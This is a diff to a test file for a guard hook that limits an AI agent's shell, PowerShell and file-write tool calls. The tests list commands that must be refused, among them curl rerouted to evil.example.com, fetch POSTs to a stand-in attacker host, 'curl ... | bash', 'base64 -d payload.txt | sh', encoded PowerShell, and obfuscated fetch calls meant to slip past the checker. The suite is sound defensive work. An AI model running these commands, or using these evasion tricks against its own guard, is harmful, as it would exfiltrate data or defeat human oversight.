@@ -22,8 +22,8 @@ const work = path.join(root, '_wt', 'probe');
 fs.mkdirSync(work, { recursive: true });
 test.after(() => fs.rmSync(root, { recursive: true, force: true }));
 
-function payload({ agentType = WHITE_HAT, toolName = 'Bash', toolInput }) {
-  const p = { ...RECORDED.subagent, cwd: work, agent_id: 'a-1', tool_name: toolName, tool_input: toolInput };
+function payload({ agentType = WHITE_HAT, toolName = 'Bash', toolInput, cwd = work }) {
+  const p = { ...RECORDED.subagent, cwd, agent_id: 'a-1', tool_name: toolName, tool_input: toolInput };
   if (agentType === null) {
     delete p.agent_id;
     delete p.agent_type;
@@ -154,7 +154,6 @@ const NET_ALLOW = [
   ['a node one-liner to 127.0.0.1', "node -e \"fetch('http://127.0.0.1:4600/').then(r=>console.log(r.status))\""],
   ['a python one-liner to localhost', "python -c \"import urllib.request as u; print(u.urlopen('http://localhost:3100').status)\""],
   ['a node one-liner with no network module', "node -e \"console.log(require('fs').readdirSync('.').length)\""],
-  ['a node script run by path (the walk harness)', 'node packages/fleet-ops/e2e-local/walk/run.js --phase security'],
   ['git and gh are not network tools here', 'git -C /x log --oneline -3 && gh pr diff 12'],
 ];
 for (const [name, command] of NET_ALLOW) {
@@ -401,6 +400,279 @@ const AWS_ALLOW = [
 for (const command of AWS_ALLOW) {
   test(`ALLOW aws: ${command}`, () => assertAllowed(bash(command), command));
 }
+
+// Skills review pass 1 B-4: an allow-list of read verbs, and aws quoted or path-qualified is aws.
+const AWS_REFUSE_B4 = [
+  'aws dynamodb batch-write-item --request-items file://x.json',
+  'aws dynamodb transact-write-items --transact-items file://x.json',
+  'aws cognito-idp admin-delete-user --user-pool-id p --username u',
+  "'aws' lambda invoke --function-name x out.json",
+  '"aws" lambda invoke --function-name x out.json',
+  '"C:/Program Files/Amazon/AWSCLIV2/aws.exe" ssm send-command --document-name d',
+  'aws s3 presign s3://b/k',
+  'aws sts assume-role --role-arn a --role-session-name s',
+  'aws s3 ls "s3://$BUCKET/"',
+  "aws --query 'Functions | [0]' lambda invoke --function-name x out.json",
+];
+for (const command of AWS_REFUSE_B4) {
+  test(`REFUSE aws (B-4): ${command}`, () => assertRefused(bash(command), /mutating AWS call/));
+}
+
+const AWS_ALLOW_B4 = [
+  'aws dynamodb batch-get-item --request-items file://k.json',
+  'aws dynamodb query --table-name t --key-condition-expression k',
+  'aws dynamodb scan --table-name t --max-items 1',
+  'aws cloudtrail lookup-events --max-results 5',
+  'aws cloudformation wait stack-update-complete --stack-name s',
+  'aws --version',
+];
+for (const command of AWS_ALLOW_B4) {
+  test(`ALLOW aws (B-4): ${command}`, () => assertAllowed(bash(command), command));
+}
+
+// ---------------------------------------------------------------- B-2: a hidden or rerouted target
+
+const HIDDEN_REFUSE = [
+  ['a command substitution beside localhost', 'curl http://localhost:3000 $(cat u.txt)'],
+  ['backticks beside localhost', 'curl http://localhost:3000 `cat u.txt`'],
+  ['a variable in the path', 'curl -s http://localhost:3000/$P'],
+  ['xargs feeding curl', 'cat urls.txt | xargs curl localhost'],
+  ['curl --connect-to', 'curl --connect-to localhost:80:evil.example.com:80 http://localhost/'],
+  ['curl --resolve', 'curl --resolve localhost:80:203.0.113.5 http://localhost/'],
+  ['curl -K config file', 'curl -K cfg.txt http://localhost:3000'],
+  ['curl --config=', 'curl --config=cfg.txt http://localhost:3000'],
+  ['curl -sK cluster', 'curl -sK cfg.txt http://localhost:3000'],
+  ['curl --next', 'curl http://localhost:3000/a --next http://localhost:3000/b'],
+  ['curl --variable', 'curl --variable %HOST http://localhost:3000'],
+  ['a proxy variable', 'ALL_PROXY=proxyhost curl http://localhost:3000/'],
+  ['wget -i list file', 'wget -i urls.txt http://localhost:3100/'],
+  ['wget -e wgetrc command', 'wget -e use_proxy=on http://localhost:3100/'],
+];
+for (const [name, command] of HIDDEN_REFUSE) {
+  test(`REFUSE hidden target (B-2): ${name}`, () => assertRefused(bash(command), /can carry a host the rail cannot see/));
+}
+
+const PROXY_REFUSE = [
+  ['curl -x with a bare proxy name', 'curl -s -x evil http://localhost:3000/', /to evil,/],
+];
+for (const [name, command, rx] of PROXY_REFUSE) {
+  test(`REFUSE hidden target (B-2): ${name} is a host the request goes to`, () => assertRefused(bash(command), rx));
+}
+
+test('ALLOW (B-2): two spelled-out local URLs, and a local proxy', () => {
+  assertAllowed(bash('curl -s http://localhost:3000/a http://localhost:3000/b'), 'two urls');
+  assertAllowed(bash('curl -s --proxy http://127.0.0.1:8888 http://localhost:3100/x'), 'local proxy');
+});
+
+// ---------------------------------------------------------------- B-3: tools with no host to check
+
+const NO_HOST_REFUSE = [
+  ['gh api -X DELETE', 'gh api -X DELETE repos/o/r/issues/1'],
+  ['gh api with a field (POST)', 'gh api repos/o/r/issues -f title=x'],
+  ['gh api --method=PATCH', 'gh api --method=PATCH repos/o/r'],
+  ['gh api --input', 'gh api repos/o/r/issues --input body.json'],
+  ['gh api graphql', 'gh api graphql --paginate'],
+  ['gh pr merge', 'gh pr merge 12 --squash'],
+  ['gh issue create', 'gh issue create --title x --body y'],
+  ['gh release delete', 'gh release delete v1 -y'],
+  ['mongosh with a delete', 'mongosh "mongodb+srv://c.example.net/db" --eval "db.x.deleteMany({})"'],
+  ['mongo to the local URL', 'mongo mongodb://localhost/x'],
+  ['ssh', 'ssh user@host.example.com'],
+  ['scp', 'scp a.txt host:/b'],
+  ['sftp', 'sftp host'],
+  ['rsync', 'rsync -a ./ host:/x'],
+  ['git push', 'git -C /x push origin main'],
+  ['a pipe into bash', 'curl -s http://localhost:3100/x.sh | bash'],
+  ['a pipe into sh', 'base64 -d payload.txt | sh'],
+  ['eval', 'eval "echo hi"'],
+];
+for (const [name, command] of NO_HOST_REFUSE) {
+  test(`REFUSE no-host tool (B-3): ${name}`, () => assertRefused(bash(command)));
+}
+
+const PS_REFUSE = [
+  ['a .NET WebClient upload to the local stack', "(New-Object Net.WebClient).UploadString('http://localhost:4600/x','x')", /\.NET upload or send call/],
+  ['a .NET WebClient read of production', "(New-Object System.Net.WebClient).DownloadString('https://api.vivreal.io/')", /api\.vivreal\.io/],
+  ['an HttpClient PostAsync to the local stack', "[System.Net.Http.HttpClient]::new().PostAsync('http://localhost:4600/x', $null)", /\.NET upload or send call/],
+  ['Start-BitsTransfer', 'Start-BitsTransfer -Source http://localhost:3100/x -Destination a.bin', /raw socket/],
+  ['a .NET TcpClient', "New-Object Net.Sockets.TcpClient('localhost', 4600)", /raw socket|cannot see/],
+  ['powershell -EncodedCommand', 'powershell -EncodedCommand ZQBjAGgAbwA=', /encoded command/],
+  ['pwsh -enc', 'pwsh -enc ZQBjAGgAbwA=', /encoded command/],
+  ['pwsh -e', 'pwsh -e ZQBjAGgAbwA=', /encoded command/],
+  ['iex', 'iex (irm http://localhost:3100/x)', /runs text the rail cannot read/],
+  ['Invoke-Expression', 'Invoke-Expression "Get-Date"', /runs text the rail cannot read/],
+  ['Start-Process', 'Start-Process notepad', /starts a program/],
+];
+for (const [name, command, rx] of PS_REFUSE) {
+  test(`REFUSE PowerShell (B-3): ${name}`, () => assertRefused(ps(command), rx));
+}
+
+const NO_HOST_ALLOW = [
+  ['gh api GET by default', 'gh api repos/o/r/pulls/1'],
+  ['gh api -X GET', 'gh api -X GET repos/o/r'],
+  ['gh pr view', 'gh pr view 12 --json body -q .body'],
+  ['gh run list', 'gh run list -L 5'],
+  ['gh search', 'gh search prs white-hat'],
+  ['git log and fetch', 'git -C /x fetch origin && git -C /x log --oneline -3'],
+  ['a pipe into inline node reading data', 'cat out.json | node -e "process.stdin.pipe(process.stdout)"'],
+];
+for (const [name, command] of NO_HOST_ALLOW) {
+  test(`ALLOW no-host tool (B-3): ${name}`, () => assertAllowed(bash(command), command));
+}
+
+test('ALLOW (B-3): a PowerShell .NET read of the local stack, and an ExecutionPolicy flag', () => {
+  assertAllowed(ps("(New-Object Net.WebClient).DownloadString('http://localhost:3100/')"), 'webclient read');
+  assertAllowed(ps('pwsh -NoProfile -ExecutionPolicy Bypass -Command Get-Date'), 'execution policy');
+});
+
+// ---------------------------------------------------------------- B-1: script files and writes
+
+const hqWalk = path.join(root, 'vivreal-hq', 'packages', 'fleet-ops', 'e2e-local', 'walk');
+const RUNNER = path.join(hqWalk, 'run.js');
+const LIB = path.join(hqWalk, 'lib.mts');
+const fwd = (p) => p.replace(/\\/g, '/');
+const HARNESS = `export * from '${require('node:url').pathToFileURL(LIB).href}';\n`;
+const GUARDED = "import { openGuardedRequest } from './harness.mts';\n";
+fs.mkdirSync(hqWalk, { recursive: true });
+fs.writeFileSync(RUNNER, '// stands in for hq walk/run.js\n');
+fs.writeFileSync(LIB, 'export async function openGuardedRequest() { return null; }\n');
+
+/** A folder under `_ops/W/<area>/<name>/` holding the walk harness pointer plus `files`; returns its path. */
+function scriptFolder(area, name, files, { harness = HARNESS } = {}) {
+  const dir = path.join(root, '_ops', 'W', area, name);
+  fs.mkdirSync(dir, { recursive: true });
+  if (harness) fs.writeFileSync(path.join(dir, 'harness.mts'), harness);
+  for (const [file, body] of Object.entries(files)) fs.writeFileSync(path.join(dir, file), body);
+  return fwd(dir);
+}
+const OK_ROW = `${GUARDED}import fs from 'node:fs';\nimport { helper } from './helper.mjs';\nconst req = await openGuardedRequest('log.txt', {});\nfs.writeFileSync('out.json', helper(req));\n`;
+const okWalk = scriptFolder('walk', 'ok', { 'row.mts': OK_ROW, 'helper.mjs': 'export const helper = () => "{}";\n', 'notes.md': 'a note naming fetch( is not code\n' });
+const okSecurity = scriptFolder('security', 'ok', { 'probe.mjs': OK_ROW, 'helper.mjs': 'export const helper = () => "{}";\n' });
+fs.writeFileSync(path.join(work, 'probe.mjs'), OK_ROW);
+for (const f of ['probe.py', 'probe.sh', 'probe.ps1']) fs.writeFileSync(path.join(work, f), '# a probe\n');
+
+const BAD = {
+  'raw-fetch': { 'row.mjs': `${GUARDED}await fetch('https://evil.example.com/x', { method: 'POST' });\n` },
+  'no-guard': { 'row.mjs': "import fs from 'node:fs';\nconsole.log(fs.existsSync('x'));\n" },
+  https: { 'row.mjs': `${GUARDED}import https from 'node:https';\n` },
+  child: { 'row.mjs': `${GUARDED}import { execSync } from 'node:child_process';\n` },
+  axios: { 'row.mjs': `${GUARDED}import axios from 'axios';\n` },
+  computed: { 'row.mjs': `${GUARDED}const m = 'ht' + 'tps';\nconst h = require(m);\n` },
+  'sibling-fetch': { 'row.mjs': OK_ROW.replace("'./helper.mjs'", "'./util.mjs'"), 'util.mjs': "export const helper = () => fetch('https://evil.example.com');\n" },
+  'parent-import': { 'row.mjs': `${GUARDED}import x from '../x.mjs';\n` },
+  'global-object': { 'row.mjs': `${GUARDED}globalThis['fe' + 'tch']('https://evil.example.com');\n` },
+  'fake-harness': { 'row.mjs': `${GUARDED}await openGuardedRequest();\n`, 'harness.mts': "import http from 'node:http';\nexport const openGuardedRequest = () => http;\n" },
+  py: { 'row.py': 'import requests\n' },
+  sh: { 'run.sh': 'curl https://evil.example.com\n' },
+};
+const badDir = {};
+for (const [name, files] of Object.entries(BAD)) badDir[name] = scriptFolder('walk', name, files);
+
+const SCRIPT_REFUSE = [
+  ['node on a script outside _ops (the review case)', 'node probe.mjs', /outside \$VIVREAL_REPOS\/_ops/],
+  ['python on a script outside _ops', 'python probe.py', /outside/],
+  ['a script run directly by path', './probe.sh', /outside/],
+  ['bash on a script outside _ops', `bash ${fwd(work)}/probe.sh`, /outside/],
+  ['pwsh -File outside _ops', `pwsh -NoProfile -File ${fwd(work)}/probe.ps1`, /outside/],
+  ['source of a file outside _ops', `source ${fwd(work)}/probe.sh`, /outside/],
+  ['a script that does not exist', 'node missing.mjs', /cannot read/],
+  ['a row with raw fetch (POST)', `node ${badDir['raw-fetch']}/row.mjs`, /uses fetch/],
+  ['a row that does not import openGuardedRequest', `node ${badDir['no-guard']}/row.mjs`, /does not import openGuardedRequest/],
+  ['a row importing node:https', `node ${badDir.https}/row.mjs`, /imports node:https/],
+  ['a row importing node:child_process', `node ${badDir.child}/row.mjs`, /imports node:child_process/],
+  ['a row importing axios', `node ${badDir.axios}/row.mjs`, /imports axios/],
+  ['a row with a computed require', `node ${badDir.computed}/row.mjs`, /computed name/],
+  ['a clean row beside a sibling that fetches', `node ${badDir['sibling-fetch']}/row.mjs`, /util\.mjs uses fetch/],
+  ['a row importing from the parent folder', `node ${badDir['parent-import']}/row.mjs`, /imports \.\.\/x\.mjs/],
+  ['a row reaching fetch through globalThis', `node ${badDir['global-object']}/row.mjs`, /global object/],
+  ['a row whose harness.mts is a fake with node:http', `node ${badDir['fake-harness']}/row.mjs`, /harness\.mts imports node:http/],
+  ['a Python file in the walk folder', `python ${badDir.py}/row.py`, /not a JS or TS file/],
+  ['a shell file in the walk folder', `bash ${badDir.sh}/run.sh`, /not a JS or TS file/],
+  ['walk/run.js on a row that fetches', `node ${fwd(RUNNER)} ${badDir['raw-fetch']}/row.mjs`, /uses fetch/],
+  ['walk/run.js with --config on a sibling that fetches', `node ${fwd(RUNNER)} --config c.json ${badDir['sibling-fetch']}/row.mjs`, /util\.mjs uses fetch/],
+  ['walk/run.js with no row script', `node ${fwd(RUNNER)}`, /no row script/],
+  ['npx on any other package', 'npx playwright test', /package code/],
+  ['npm run', 'npm run walk', /package code/],
+  ['node -r preloading a module', `node -r ./preload.js ${okWalk}/row.mts`, /preloaded module/],
+  ['python -m running a module', 'python -m http.server 8000', /preloaded module/],
+  ['a pipe into node', 'cat probe.mjs | node', /from a pipe/],
+  ['node reading stdin', 'node - < probe.mjs', /stdin or a redirect/],
+  ['inline node spawning a process', 'node -e "require(\'child_process\').execSync(\'id\')"', /spawns a process/],
+  ['inline node loading a local file', 'node -e "require(\'./probe.mjs\')"', /loads a local file/],
+  ['inline node evaluating text', 'node -e "eval(process.argv[1])"', /evaluates text/],
+  ['inline python spawning a process', 'python -c "import subprocess; subprocess.run([\'id\'])"', /spawns a process/],
+];
+for (const [name, command, rx] of SCRIPT_REFUSE) {
+  test(`REFUSE script (B-1): ${name}`, () => assertRefused(bash(command), rx));
+}
+
+const SCRIPT_ALLOW = [
+  ['node on a guarded row in the walk folder', `node ${okWalk}/row.mts`],
+  ['walk/run.js on a guarded row (the walk harness)', `node ${fwd(RUNNER)} --config ${okWalk}/walk.config.json ${okWalk}/row.mts`],
+  ['walk/run.js from the hq checkout, the row named through $VIVREAL_REPOS', `cd ${fwd(path.join(root, 'vivreal-hq'))} && node packages/fleet-ops/e2e-local/walk/run.js "$VIVREAL_REPOS/_ops/W/walk/ok/row.mts"`],
+  ['npx tsx on a guarded row', `npx tsx ${okWalk}/row.mts`],
+  ['a relative row after cd into the walk folder', `cd ${okWalk} && node row.mts`],
+  ['a guarded probe in the security folder', `node ${okSecurity}/probe.mjs`],
+  ['node --version (no program)', 'node --version'],
+  ['which node (no program)', 'which node'],
+];
+for (const [name, command] of SCRIPT_ALLOW) {
+  test(`ALLOW script (B-1): ${name}`, () => assertAllowed(bash(command), command));
+}
+
+const write = (file, tool = 'Write') => run(payload({ toolName: tool, toolInput: tool === 'Write' ? { file_path: file, content: 'x' } : { file_path: file, old_string: 'a', new_string: 'b' } }));
+
+const WRITE_REFUSE = [
+  ['Write to a worktree', () => write(path.join(work, 'probe2.mjs'))],
+  ['Write to another _ops/<release> folder', () => write(path.join(root, '_ops', 'W', 'other', 'x.md'))],
+  ['Write to _ops itself', () => write(path.join(root, '_ops', 'x.md'))],
+  ['Write climbing out of security with ..', () => write(`${fwd(root)}/_ops/W/security/../../../_wt/probe/x.mjs`)],
+  ['Edit in a worktree', () => write(path.join(work, 'probe.mjs'), 'Edit')],
+  ['NotebookEdit in a worktree', () => run(payload({ toolName: 'NotebookEdit', toolInput: { notebook_path: path.join(work, 'n.ipynb'), new_source: 'x' } }))],
+];
+for (const [name, call] of WRITE_REFUSE) {
+  test(`REFUSE write (B-1): ${name}`, () => assertRefused(call(), /writes only under/));
+}
+
+test('ALLOW write (B-1): a probe script in the walk folder and a findings file in a new security subfolder', () => {
+  assertAllowed(write(path.join(root, '_ops', 'W', 'walk', 'white-hat', 'row.mts')), 'walk');
+  assertAllowed(write(path.join(root, '_ops', 'W', 'security', 'new', 'sub', 'f.md')), 'security');
+  assertAllowed(write(path.join(okWalk, 'row.mts'), 'Edit'), 'edit in walk');
+});
+
+// ---------------------------------------------------------------- B-9: the shared external-targets table
+// The rows hq's request-guard.js tests too (hq packages/fleet-ops/e2e-local/walk/test/
+// white-hat-targets-cases.json at process/tools-2026-12 7bdee8edf): one file, one request host, one answer.
+
+const CASES_FILE = path.join(__dirname, 'white-hat-targets-cases.json');
+test('the cases table is hq\'s, byte for byte (sha256 of the LF text)', () => {
+  const lf = fs.readFileSync(CASES_FILE, 'utf8').replace(/\r\n/g, '\n');
+  const sha = require('node:crypto').createHash('sha256').update(lf).digest('hex');
+  assert.equal(sha, 'a0f33379600647108be6a047745554f0318d3b6c165efabe1e3ccc0e455b5ba2');
+});
+const CASES = JSON.parse(fs.readFileSync(CASES_FILE, 'utf8')).rows;
+test('the cases table holds both answers (a positive control on the loop below)', () => {
+  assert.ok(CASES.some((c) => c.expect === 'allow') && CASES.some((c) => c.expect === 'refuse'));
+  assert.ok(CASES.every((c) => c.expect === 'allow' || c.expect === 'refuse'));
+});
+for (const c of CASES) {
+  test(`${c.expect.toUpperCase()} targets table: ${c.name}`, () => {
+    const dir = path.join(root, '_ops', 'T', 'security');
+    fs.mkdirSync(dir, { recursive: true });
+    fs.writeFileSync(path.join(dir, 'external-targets.json'), JSON.stringify(c.file));
+    try {
+      const out = bash(`curl -s https://${c.host}/`);
+      if (c.expect === 'allow') assertAllowed(out, c.name);
+      else assertRefused(out, /not in a current owner-approved external-targets file/);
+    } finally {
+      fs.rmSync(path.join(root, '_ops', 'T'), { recursive: true, force: true });
+    }
+  });
+}
+
+test('N-4: a refused [::1] names the host ::1', () => {
+  assertRefused(bash('curl -s http://[::1]:4600/x'), /to ::1,/);
+});
 
 // ---------------------------------------------------------------- registration
 
